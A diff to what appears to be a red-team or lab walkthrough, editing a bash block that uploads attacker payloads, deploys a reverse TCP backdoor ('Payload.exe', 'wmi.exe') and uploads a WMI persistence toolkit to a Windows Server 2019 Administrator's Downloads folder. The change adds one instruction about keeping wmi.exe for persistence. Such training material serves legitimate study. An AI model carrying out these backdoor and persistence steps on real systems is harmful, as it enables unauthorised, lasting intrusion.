@@ -392,7 +392,7 @@ upload /home/attacker/payload.exe
 
 ```bash
 # Follow "General step: Create reverse TCP backdoor" and deploy TWO malicious files called "Payload.exe" and "wmi.exe".
-# Run "Payload.exe" on Windows Server 2019 first.
+# Run "Payload.exe" on Windows Server 2019 first and keep "wmi.exe" for WMI persistence.
 
 # Deploy "Wmi-Persistence"
 upload /home/attacker/Wmi-Persistence-master C:\\Users\\Administrator\\Downloads
